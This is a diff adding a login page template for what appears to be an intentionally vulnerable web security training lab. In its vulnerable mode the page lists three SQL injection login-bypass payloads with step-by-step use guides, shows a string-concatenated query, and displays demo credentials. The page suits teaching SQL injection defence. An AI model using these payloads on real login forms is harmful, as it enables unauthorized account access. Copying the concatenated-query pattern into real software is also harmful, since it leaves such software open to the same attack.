@@ -1,0 +1,263 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Login — NexPhone Security Lab</title>
+  <script src="{{ url_for('static', filename='theme.js') }}"></script>
+  <link rel="stylesheet" href="{{ url_for('static', filename='style.css') }}">
+</head>
+<body>
+
+<nav class="nav">
+  <div style="display:flex; align-items:center; gap: 1rem;">
+    <a href="{{ url_for('index') }}" class="nav-brand"><span>⬡</span> {{ _('nav_brand') }}</a>
+    <div class="lang-toggle" style="font-size: 0.8rem;">
+      {% if lang == 'en' %}
+      <a href="{{ url_for('set_lang', lang_code='en') }}" style="text-decoration: none; color: var(--accent); font-weight: bold;">EN</a>
+      {% else %}
+      <a href="{{ url_for('set_lang', lang_code='en') }}" style="text-decoration: none; color: var(--text-muted); font-weight: normal;">EN</a>
+      {% endif %}
+      | 
+      {% if lang == 'vi' %}
+      <a href="{{ url_for('set_lang', lang_code='vi') }}" style="text-decoration: none; color: var(--accent); font-weight: bold;">VI</a>
+      {% else %}
+      <a href="{{ url_for('set_lang', lang_code='vi') }}" style="text-decoration: none; color: var(--text-muted); font-weight: normal;">VI</a>
+      {% endif %}
+    </div>
+    <!-- Theme Toggle -->
+    <button class="theme-toggle" id="themeToggle" onclick="toggleTheme()" title="Toggle Light/Dark Mode"></button>
+  </div>
+  <ul class="nav-links">
+    <li><a href="{{ url_for('index') }}">{{ _('nav_shop') }}</a></li>
+  </ul>
+  {% if secure_mode %}
+  <span class="mode-badge secure">{{ _('mode_secure') }}</span>
+  {% else %}
+  <span class="mode-badge vuln">{{ _('mode_vuln') }}</span>
+  {% endif %}
+</nav>
+
+<div class="container page-wrapper" style="display:flex;gap:2.5rem;flex-wrap:wrap;align-items:flex-start;">
+
+  <!-- Login Form -->
+  <div style="flex:1;min-width:280px;max-width:460px;">
+    <div class="hero" style="padding-bottom:1.5rem;">
+      <p class="hero-label">{{ _('auth_label') }}</p>
+      <h1 class="page-title">{{ _('login_title') }}</h1>
+      <p class="page-subtitle">
+        {% if not secure_mode %}
+        {{ _('login_vuln_desc') }}
+        {% else %}
+        {{ _('login_sec_desc') }}
+        {% endif %}
+      </p>
+    </div>
+
+    {% if error %}
+    <div class="alert alert-danger">⚠ {{ error }}</div>
+    {% endif %}
+
+    <div class="form-card" style="max-width:100%;">
+      <form method="POST" action="{{ url_for('login') }}" autocomplete="off">
+        <div class="form-group">
+          <label class="form-label">{{ _('login_username') }}</label>
+          <input type="text" name="username" class="form-control"
+                 placeholder="{{ _('login_username_pl') }}" required>
+        </div>
+        <div class="form-group">
+          <label class="form-label">{{ _('login_password') }}</label>
+          <input type="text" name="password" class="form-control"
+                 placeholder="{{ _('login_password_pl') }}"
+                 style="font-family:var(--mono);">
+          <p style="font-size:.75rem;color:var(--text-muted);margin-top:.35rem;">
+            {{ _('login_plain_help') }}
+          </p>
+        </div>
+        <button type="submit" class="btn btn-primary" style="width:100%;justify-content:center;">
+          {{ _('btn_signin') }}
+        </button>
+      </form>
+    </div>
+
+    <!-- Raw SQL display (vulnerable mode) -->
+    {% if raw_sql %}
+    <div style="margin-top:1.5rem;">
+      <p style="font-family:var(--mono);font-size:.7rem;color:var(--danger);text-transform:uppercase;letter-spacing:1px;margin-bottom:.5rem;">
+        {{ _('sql_executed') }}
+      </p>
+      <div class="sql-box">{{ raw_sql }}</div>
+    </div>
+    {% endif %}
+
+    <!-- Demo credentials -->
+    <div class="card" style="margin-top:1.5rem;">
+      <div class="card-body">
+        <p style="font-family:var(--mono);font-size:.7rem;color:var(--text-muted);text-transform:uppercase;letter-spacing:1px;margin-bottom:.75rem;">
+          {{ _('demo_creds') }}
+        </p>
+        <table class="data-table">
+          <thead>
+            <tr><th>{{ _('login_username') }}</th><th>{{ _('login_password') }}</th><th>Role</th></tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td><span class="code-inline">admin</span></td>
+              <td><span class="code-inline">admin123</span></td>
+              <td><span class="role-badge admin">admin</span></td>
+            </tr>
+            <tr>
+              <td><span class="code-inline">user1</span></td>
+              <td><span class="code-inline">pass1</span></td>
+              <td><span class="role-badge customer">customer</span></td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+  </div>
+
+  <!-- Attack Lab Panel -->
+  {% if not secure_mode %}
+  <div style="flex:1;min-width:280px;max-width:440px;">
+    <div class="lab-panel" style="margin-top:0;">
+      <div class="lab-panel-title">{{ _('lab_auth_title') }}</div>
+
+      <p style="color:var(--text-muted);font-size:.82rem;line-height:1.6;margin-bottom:1.25rem;">
+        {{ _('lab_auth_desc') }}
+      </p>
+
+      <!-- How the query looks -->
+      <p style="font-family:var(--mono);font-size:.7rem;color:var(--text-muted);margin-bottom:.4rem;">{{ _('lab_auth_tpl') }}</p>
+      <div class="sql-box">SELECT * FROM users WHERE username = '{username}' AND password = '{password}'</div>
+
+      <p style="font-family:var(--mono);font-size:.7rem;color:var(--warning);text-transform:uppercase;letter-spacing:1px;margin:1rem 0 .5rem;">
+        {{ _('lab_auth_click') }}
+      </p>
+      <ul class="payload-list">
+        <li class="payload-item" onclick="showPayloadGuide(0)">
+          ' OR '1'='1' --
+        </li>
+        <li class="payload-item" onclick="showPayloadGuide(1)">
+          admin' --
+        </li>
+        <li class="payload-item" onclick="showPayloadGuide(2)">
+          ' OR 1=1 --
+        </li>
+      </ul>
+
+      <div style="margin-top:1.25rem;padding:.75rem;background:rgba(255,186,8,.06);border:1px solid rgba(255,186,8,.2);border-radius:8px;">
+        <p style="font-size:.78rem;color:var(--warning);line-height:1.6;">
+          <strong>⚠ {{ _('lab_auth_precedence_title') }}</strong><br>
+          {{ _('lab_auth_precedence_desc') }}
+        </p>
+      </div>
+
+      <div style="margin-top:.75rem;padding:.75rem;background:rgba(79,158,255,.06);border:1px solid rgba(79,158,255,.2);border-radius:8px;">
+        <p style="font-size:.78rem;color:var(--accent);line-height:1.6;">
+          <strong>{{ _('lab_auth_def') }}</strong> {{ _('lab_auth_def_desc') }}
+        </p>
+      </div>
+    </div>
+  </div>
+
+  <!-- Payload Guide Modal -->
+  <div class="payload-modal-overlay" id="payloadModal" onclick="if(event.target===this)closePayloadGuide()">
+    <div class="payload-modal">
+      <div class="payload-modal-header">
+        <span id="modalTitle">Payload Guide</span>
+        <button onclick="closePayloadGuide()" style="background:none;border:none;color:var(--text-muted);font-size:1.2rem;cursor:pointer;">✕</button>
+      </div>
+      <div class="payload-modal-body" id="modalBody"></div>
+    </div>
+  </div>
+
+  <script>
+  const loginGuides = [
+    {
+      title: "Auth Bypass — ' OR '1'='1' --",
+      steps: [
+        { label: "Username", value: "' OR '1'='1' --", desc: "Paste this into the Username field" },
+        { label: "Password", value: "(anything)", desc: "Type anything — it's commented out by --" },
+        { label: "Click", value: "Sign In →", desc: "Submit the form" }
+      ],
+      sql: "SELECT * FROM users WHERE username = '' OR '1'='1' --' AND password = '...'",
+      explain: "The -- comments out the password check entirely. OR '1'='1' is always TRUE, so the query returns ALL users. The app logs in as the first row = admin."
+    },
+    {
+      title: "Direct Admin — admin' --",
+      steps: [
+        { label: "Username", value: "admin' --", desc: "Paste this into the Username field" },
+        { label: "Password", value: "(anything)", desc: "Type anything — it's commented out by --" },
+        { label: "Click", value: "Sign In →", desc: "Submit the form" }
+      ],
+      sql: "SELECT * FROM users WHERE username = 'admin' --' AND password = '...'",
+      explain: "Closes the username string after 'admin', then -- comments out the rest. Returns the admin row without checking password."
+    },
+    {
+      title: "Auth Bypass — ' OR 1=1 --",
+      steps: [
+        { label: "Username", value: "' OR 1=1 --", desc: "Paste this into the Username field" },
+        { label: "Password", value: "(anything)", desc: "Type anything — it's commented out by --" },
+        { label: "Click", value: "Sign In →", desc: "Submit the form" }
+      ],
+      sql: "SELECT * FROM users WHERE username = '' OR 1=1 --' AND password = '...'",
+      explain: "Same logic as the first payload. 1=1 is always TRUE (no quotes needed for integers). Returns all users → logs in as admin."
+    }
+  ];
+
+  function showPayloadGuide(index) {
+    const guide = loginGuides[index];
+    const modal = document.getElementById('payloadModal');
+    document.getElementById('modalTitle').textContent = guide.title;
+
+    let html = '<div class="payload-steps">';
+    guide.steps.forEach((step, i) => {
+      html += `<div class="payload-step">
+        <div class="payload-step-num">${i + 1}</div>
+        <div class="payload-step-content">
+          <div class="payload-step-label">${step.label}</div>
+          <div class="payload-step-value">${step.value}</div>
+          <div class="payload-step-desc">${step.desc}</div>
+        </div>
+      </div>`;
+    });
+    html += '</div>';
+    html += `<div class="payload-sql-preview">
+      <div class="payload-sql-label">Resulting SQL:</div>
+      <div class="sql-box" style="margin:0.5rem 0;">${guide.sql}</div>
+    </div>`;
+    html += `<div class="payload-explain">${guide.explain}</div>`;
+
+    document.getElementById('modalBody').innerHTML = html;
+    modal.classList.add('active');
+  }
+
+  function closePayloadGuide() {
+    document.getElementById('payloadModal').classList.remove('active');
+  }
+
+  document.addEventListener('keydown', e => { if (e.key === 'Escape') closePayloadGuide(); });
+  </script>
+  {% else %}
+  <!-- Secure mode explanation -->
+  <div style="flex:1;min-width:280px;max-width:440px;">
+    <div class="lab-panel" style="margin-top:0;border-color:rgba(46,213,115,.3);">
+      <div class="lab-panel-title" style="color:var(--success);">{{ _('lab_sec_auth_title') }}</div>
+      <p style="color:var(--text-muted);font-size:.85rem;line-height:1.6;margin-bottom:1rem;">
+        {{ _('lab_sec_auth_desc1') }}<strong style="color:var(--success);">{{ _('lab_sec_auth_desc2') }}</strong>{{ _('lab_sec_auth_desc3') }}
+      </p>
+      <div class="sql-box secure">SELECT * FROM users WHERE username = ?
+-- Input bound as a value, not executable code</div>
+      <p style="color:var(--text-muted);font-size:.82rem;margin-top:1rem;">
+        {{ _('lab_sec_auth_end') }}
+      </p>
+    </div>
+  </div>
+  {% endif %}
+
+</div>
+
+<footer class="footer">{{ _('footer_text') }}</footer>
+</body>
+</html>
